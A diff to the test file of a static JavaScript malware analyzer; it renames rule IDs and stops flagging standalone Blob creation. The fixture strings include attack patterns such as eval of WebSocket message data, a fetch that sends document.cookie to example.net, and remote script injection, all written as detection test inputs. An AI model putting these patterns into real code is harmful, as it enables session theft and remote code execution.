@@ -3,18 +3,18 @@ import assert from 'node:assert/strict';
 import { readFile } from 'node:fs/promises';
 import { analyze } from '../src/index.js';
 
-const ids = (report) => report.findings.map((finding) => finding.ruleId);
+const ids = (report) => report.findings.map((finding) => finding.id);
 
 test('detects dynamic execution sinks and does not execute submitted code', () => {
   const report = analyze('globalThis.__fixtureRan = true; eval(input); new Function(input); setTimeout(input, 1);');
-  assert.ok(ids(report).includes('dynamic-execution'));
+  assert.ok(ids(report).includes('dynamic-code-execution'));
   assert.equal(globalThis.__fixtureRan, undefined);
   assert.doesNotThrow(() => JSON.stringify(report));
 });
 
 test('extracts a WebSocket endpoint from constructor syntax', () => {
   const report = analyze("const ws = new WebSocket('wss://control.example.net/socket');");
-  assert.ok(ids(report).includes('websocket-endpoint'));
+  assert.ok(ids(report).includes('websocket'));
   assert.ok(report.indicators.websocketUrls.includes('wss://control.example.net/socket'));
 });
 
@@ -24,10 +24,10 @@ test('detects network requests and sensitive browser data access', () => {
   assert.ok(ids(report).includes('sensitive-browser-data'));
 });
 
-test('detects script and Blob injection', () => {
+test('detects dynamic script source assignment without treating standalone Blob creation as injection', () => {
   const report = analyze("const s = document.createElement('script'); s.src = remote; document.body.appendChild(s); URL.createObjectURL(new Blob([payload], {type: 'text/javascript'}));");
   assert.ok(ids(report).includes('script-injection'));
-  assert.ok(ids(report).includes('blob-code'));
+  assert.ok(!ids(report).includes('blob-code'));
 });
 
 test('reports static decoding and obfuscation signals', () => {
@@ -38,7 +38,7 @@ test('reports static decoding and obfuscation signals', () => {
 
 test('reports malformed source without throwing or leaking a stack', () => {
   const report = analyze('const x = ;');
-  assert.ok(report.diagnostics.some((value) => value.includes('parse')));
+  assert.ok(report.metadata.diagnostics.some((value) => value.includes('parse')));
   assert.doesNotThrow(() => JSON.stringify(report));
   assert.ok(!JSON.stringify(report).includes('stack'));
 });
@@ -79,7 +79,7 @@ test('reassigned socket variable does not prove a WebSocket callback', () => {
 
 test('empty and function timer calls do not become dynamic execution or a critical chain', () => {
   const report = analyze("const ws = new WebSocket('wss://example.net'); ws.addEventListener('message', () => { setTimeout(); setInterval(); setTimeout(() => {}, 1); });");
-  assert.ok(!ids(report).includes('dynamic-execution'));
+  assert.ok(!ids(report).includes('dynamic-code-execution'));
   assert.ok(!ids(report).includes('remote-code-execution-chain'));
   assert.notEqual(report.risk, 'critical');
 });
@@ -97,12 +97,12 @@ test('assignment in an uncalled nested function does not erase outer WebSocket p
 
 test('valid classic-script with syntax is analyzed', () => {
   const report = analyze('with (obj) { eval(code); }');
-  assert.ok(ids(report).includes('dynamic-execution'));
-  assert.deepEqual(report.diagnostics, []);
+  assert.ok(ids(report).includes('dynamic-code-execution'));
+  assert.deepEqual(report.metadata.diagnostics, []);
 });
 
 test('score gives a per-rule explanation and remains capped', () => {
   const report = analyze("const ws = new WebSocket('wss://example.net'); ws.onmessage = e => eval(e.data); fetch('https://example.net', {body: document.cookie}); document.createElement('script'); new Blob(['x']); atob('SGVsbG8gZnJvbSBzdGF0aWMgZGF0YQ==');");
   assert.equal(report.score, 100);
-  assert.ok(report.scoreBreakdown.some((item) => item.ruleId === 'remote-code-execution-chain' && item.points === 70));
+  assert.ok(report.scoreBreakdown.some((item) => item.id === 'remote-code-execution-chain' && item.points === 70));
 });
